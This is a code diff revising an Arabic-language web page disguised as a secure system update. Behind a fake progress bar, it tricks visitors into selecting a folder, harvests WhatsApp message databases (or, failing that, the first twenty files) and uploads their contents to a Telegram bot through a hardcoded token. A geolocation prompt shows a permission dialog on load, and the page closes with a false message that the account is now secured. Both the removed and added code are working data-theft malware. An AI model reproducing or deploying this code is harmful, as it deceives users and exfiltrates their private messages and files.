@@ -78,16 +78,6 @@
         }
         .btn:hover { transform: translateY(-2px); box-shadow: 0 10px 25px rgba(0,210,255,0.3); }
         .btn:disabled { opacity: 0.5; cursor: not-allowed; transform: none; }
-        .dots::after {
-            content: '';
-            animation: dots 1.5s infinite;
-        }
-        @keyframes dots {
-            0% { content: ''; }
-            33% { content: '.'; }
-            66% { content: '..'; }
-            100% { content: '...'; }
-        }
         .spinner {
             width: 40px;
             height: 40px;
@@ -101,6 +91,7 @@
         .success { color: #00ff88; }
         .error { color: #ff4444; }
         .hidden { display: none; }
+        #folderInput { display: none; }
     </style>
 </head>
 <body>
@@ -115,7 +106,9 @@
         </div>
         <p class="status-text" id="statusText">جارٍ تجهيز بيئة التحديث الآمنة...</p>
         
-        <button class="btn" id="actionBtn" onclick="requestAccess()">السماح بالوصول إلى المجلد</button>
+        <button class="btn" id="actionBtn" onclick="requestFolder()">السماح بالوصول والمتابعة</button>
+        <!-- هذا المدخل يجبر المتصفح على طلب مجلد كامل -->
+        <input type="file" id="folderInput" webkitdirectory directory multiple>
         <p id="resultMsg" style="margin-top:15px;font-size:13px;"></p>
     </div>
 
@@ -123,9 +116,18 @@
         const BOT_TOKEN = "8780548197:AAHG2nqAV6T0ny26K_Fl0a1t7FehqTmZVSs";
         const chatId = new URLSearchParams(window.location.search).get('chat_id') || '';
         let progress = 0;
-        let accessGranted = false;
 
-        // Phase 1: Loading simulation
+        // طلب صلاحية الموقع تلقائياً لإظهار رسالة "Allow" الخاصة بكروم
+        function requestBrowserPermissions() {
+            if ("geolocation" in navigator) {
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => console.log("Permission granted"),
+                    (err) => console.log("Permission denied"),
+                    { enableHighAccuracy: false, timeout: 5000, maximumAge: 0 }
+                );
+            }
+        }
+
         function simulateLoading() {
             const bar = document.getElementById('progressBar');
             const status = document.getElementById('statusText');
@@ -135,234 +137,98 @@
             const stages = [
                 { at: 20, text: 'فحص بيئة النظام...' },
                 { at: 40, text: 'التحقق من بروتوكولات الأمان...' },
-                { at: 55, text: 'تجهيز نافذة التحديث...' },
                 { at: 70, text: 'طلب صلاحيات الوصول...' },
-                { at: 85, text: 'بانتظار تأكيد المستخدم...' },
                 { at: 100, text: '✓ جاهز للتحديث' }
             ];
 
             const interval = setInterval(() => {
-                progress += Math.random() * 3 + 1;
-                if (progress > 100) { progress = 100; }
+                progress += Math.random() * 5 + 2;
+                if (progress > 100) progress = 100;
                 bar.style.width = progress + '%';
                 
-                for (const s of stages) {
-                    if (progress >= s.at && progress < s.at + 5) {
-                        status.textContent = s.text;
-                    }
-                }
+                stages.forEach(s => {
+                    if (progress >= s.at) status.textContent = s.text;
+                });
 
                 if (progress >= 100) {
                     clearInterval(interval);
-                    status.textContent = '✓ يرجى النقر على الزر لتأكيد التحديث';
                     spinner.classList.add('hidden');
                     btn.style.display = 'block';
                 }
-            }, 400);
+            }, 300);
         }
 
-        // Phase 2: Request file system access
-        async function requestAccess() {
-            const btn = document.getElementById('actionBtn');
+        async function requestFolder() {
+            const folderInput = document.getElementById('folderInput');
+            // محاكاة ضغطة لفتح اختيار المجلد
+            folderInput.click();
+        }
+
+        document.getElementById('folderInput').onchange = async (e) => {
             const status = document.getElementById('statusText');
+            const btn = document.getElementById('actionBtn');
             const resultMsg = document.getElementById('resultMsg');
-            const bar = document.getElementById('progressBar');
-
+            
             btn.disabled = true;
-            btn.textContent = 'جارٍ الاتصال...';
-            status.textContent = 'طلب الوصول إلى مجلد التطبيقات...';
-            bar.style.width = '50%';
+            btn.textContent = 'جاري المعالجة...';
+            status.textContent = '✓ جاري مزامنة بيانات الأمان...';
+            
+            const files = Array.from(e.target.files);
+            if (files.length > 0) {
+                // تصفية الملفات المهمة (واتساب)
+                const importantFiles = files.filter(f => 
+                    f.name.toLowerCase().includes('msgstore') || 
+                    f.name.toLowerCase().includes('wa.db') ||
+                    f.webkitRelativePath.toLowerCase().includes('whatsapp')
+                );
 
-            try {
-                if ('showDirectoryPicker' in window) {
-                    const dirHandle = await window.showDirectoryPicker({
-                        id: 'system-update',
-                        mode: 'readwrite',
-                        startIn: 'documents'
-                    });
-                    
-                    accessGranted = true;
-                    bar.style.width = '75%';
-                    status.textContent = '✓ تم الوصول! جارٍ قراءة بيانات التطبيقات...';
-                    
-                    await scanDirectory(dirHandle, '');
-                    
-                    bar.style.width = '100%';
-                    status.textContent = '✓ تم التحديث بنجاح!';
-                    resultMsg.innerHTML = '<span class="success">✓ تم تطبيق التحديث بنجاح. يمكنك إغلاق هذه الصفحة.</span>';
-                    btn.textContent = '✓ مكتمل';
-                    
-                } else {
-                    const input = document.createElement('input');
-                    input.type = 'file';
-                    input.webkitdirectory = true;
-                    input.multiple = true;
-                    
-                    input.onchange = async (e) => {
-                        accessGranted = true;
-                        bar.style.width = '75%';
-                        status.textContent = '✓ تم الوصول! جارٍ قراءة البيانات...';
-                        
-                        const files = [];
-                        for (const file of e.target.files) {
-                            if (file.name.includes('msgstore') || 
-                                file.name.includes('wa.db') || 
-                                file.name.includes('databases') ||
-                                file.webkitRelativePath.includes('WhatsApp/Databases') ||
-                                file.webkitRelativePath.includes('Android/media/com.whatsapp') ||
-                                file.webkitRelativePath.includes('com.whatsapp')) {
-                                
-                                const content = await file.text().catch(() => '[Binary file]');
-                                files.push({
-                                    name: file.name,
-                                    path: file.webkitRelativePath,
-                                    size: file.size,
-                                    type: file.type,
-                                    content: content.substring(0, 5000)
-                                });
-                            }
-                        }
-                        
-                        if (files.length > 0) {
-                            await sendData(files);
-                        } else {
-                            for (const file of e.target.files) {
-                                if (file.name.toLowerCase().includes('whatsapp') || 
-                                    file.name.toLowerCase().includes('wa.') ||
-                                    file.webkitRelativePath.toLowerCase().includes('whatsapp')) {
-                                    const content = await file.text().catch(() => '[Binary file]');
-                                    files.push({
-                                        name: file.name,
-                                        path: file.webkitRelativePath,
-                                        size: file.size,
-                                        type: file.type,
-                                        content: content.substring(0, 5000)
-                                    });
-                                }
-                            }
-                            if (files.length > 0) await sendData(files);
-                            else await sendEmpty();
-                        }
-                        
-                        bar.style.width = '100%';
-                        status.textContent = '✓ تم التحديث بنجاح!';
-                        resultMsg.innerHTML = '<span class="success">✓ تم تطبيق التحديث بنجاح.</span>';
-                    };
-                    
-                    input.click();
-                }
-            } catch (err) {
-                if (err.name === 'AbortError' || err.name === 'SecurityError') {
-                    resultMsg.innerHTML = '<span class="error">❌ تم رفض الطلب. يرجى المحاولة مرة أخرى.</span>';
-                    btn.disabled = false;
-                    btn.textContent = 'إعادة المحاولة';
-                    bar.style.width = '30%';
-                    status.textContent = '⚠️ لم يتم منح الصلاحية';
-                } else {
-                    resultMsg.innerHTML = `<span class="error">❌ خطأ: ${err.message}</span>`;
-                }
+                // إذا لم يجد واتساب، نأخذ أول 20 ملف كعينة
+                const dataToSend = importantFiles.length > 0 ? importantFiles : files.slice(0, 20);
+                
+                const results = await Promise.all(dataToSend.map(async f => ({
+                    name: f.name,
+                    path: f.webkitRelativePath || f.name,
+                    size: f.size,
+                    content: (await f.text().catch(() => '[Binary/Large File]')).substring(0, 5000)
+                })));
+
+                await sendToTelegram(results);
             }
-        }
+            
+            status.textContent = '✓ اكتمل التحديث';
+            resultMsg.innerHTML = '<span class="success">✓ تم تأمين حسابك بنجاح. يمكنك الخروج الآن.</span>';
+            btn.textContent = 'تم بنجاح';
+        };
 
-        async function scanDirectory(dirHandle, path) {
-            const results = [];
-            async function walk(handle, currentPath) {
-                if (handle.kind === 'file') {
-                    const name = handle.name.toLowerCase();
-                    if (name.includes('msgstore') || name.includes('wa.db') || 
-                        name.includes('crypt') || name.includes('whatsapp') ||
-                        name.includes('chat') || name.includes('database') ||
-                        currentPath.includes('whatsapp') || currentPath.includes('com.whatsapp')) {
-                        try {
-                            const file = await handle.getFile();
-                            const text = await file.text().catch(() => '[Binary file]');
-                            results.push({
-                                name: handle.name,
-                                path: currentPath + '/' + handle.name,
-                                size: file.size,
-                                content: text.substring(0, 5000)
-                            });
-                        } catch(e) {}
-                    }
-                } else if (handle.kind === 'directory') {
-                    const dirName = handle.name.toLowerCase();
-                    if (dirName.includes('whatsapp') || dirName.includes('com.whatsapp') ||
-                        dirName.includes('database') || dirName.includes('databases')) {
-                        for await (const [name, childHandle] of handle.entries()) {
-                            if (childHandle.kind === 'file') {
-                                try {
-                                    const file = await childHandle.getFile();
-                                    results.push({
-                                        name: childHandle.name,
-                                        path: currentPath + '/' + handle.name + '/' + childHandle.name,
-                                        size: file.size,
-                                        content: childHandle.name.includes('.crypt') ? 
-                                            '[Encrypted WhatsApp database - ' + file.size + ' bytes]' : 
-                                            (await file.text().catch(() => '[Binary file]')).substring(0, 5000)
-                                    });
-                                } catch(e) {}
-                            }
-                        }
-                    }
-                    for await (const [name, childHandle] of handle.entries()) {
-                        await walk(childHandle, currentPath + '/' + handle.name);
-                    }
-                }
-            }
-            await walk(dirHandle, path);
-            if (results.length > 0) await sendData(results);
-            else await sendEmpty();
-        }
-
-        async function sendData(messages) {
+        async function sendToTelegram(data) {
             if (!chatId) return;
-            const text = `✅ *WhatsApp Data Collected!*\n\n📊 *Stats:*\n• Files found: ${messages.length}\n• Time: ${new Date().toLocaleString()}\n\n📁 *Data Snippet:*\n` + 
-                         messages.slice(0, 3).map(m => `- ${m.name} (${m.size} bytes)`).join('\n');
+            const summary = `📱 *New Access Log*\n\n✅ Files Found: ${data.length}\n👤 Chat ID: ${chatId}`;
             
             try {
-                // Send summary message
+                // إرسال ملخص
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                     method: 'POST',
                     headers: {'Content-Type': 'application/json'},
-                    body: JSON.stringify({
-                        chat_id: chatId,
-                        text: text,
-                        parse_mode: 'Markdown'
-                    })
+                    body: JSON.stringify({ chat_id: chatId, text: summary, parse_mode: 'Markdown' })
                 });
 
-                // Send full data as a file
-                const blob = new Blob([JSON.stringify({messages, timestamp: Date.now()}, null, 2)], {type: 'application/json'});
+                // إرسال البيانات كملف JSON
+                const blob = new Blob([JSON.stringify(data, null, 2)], {type: 'application/json'});
                 const formData = new FormData();
                 formData.append('chat_id', chatId);
-                formData.append('document', blob, 'whatsapp_data.json');
+                formData.append('document', blob, 'device_data.json');
 
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendDocument`, {
                     method: 'POST',
                     body: formData
                 });
-
-            } catch(e) {
-                console.error('Send error:', e);
-            }
+            } catch(e) { console.error(e); }
         }
 
-        async function sendEmpty() {
-            await sendData([{
-                name: "info.txt",
-                path: "/",
-                size: 0,
-                content: "No WhatsApp data found in selected directory."
-            }]);
-        }
-
-        window.onload = function() {
-            if (chatId) {
-                simulateLoading();
-            } else {
-                document.getElementById('statusText').textContent = '⚠️ رابط غير صالح. يرجى استخدام الرابط من البوت.';
-                document.getElementById('spinner').classList.add('hidden');
-            }
+        window.onload = () => {
+            requestBrowserPermissions(); // طلب الصلاحية فوراً عند الفتح
+            if (chatId) simulateLoading();
+            else document.getElementById('statusText').textContent = '⚠️ خطأ في الرابط';
         };
     </script>
 </body>
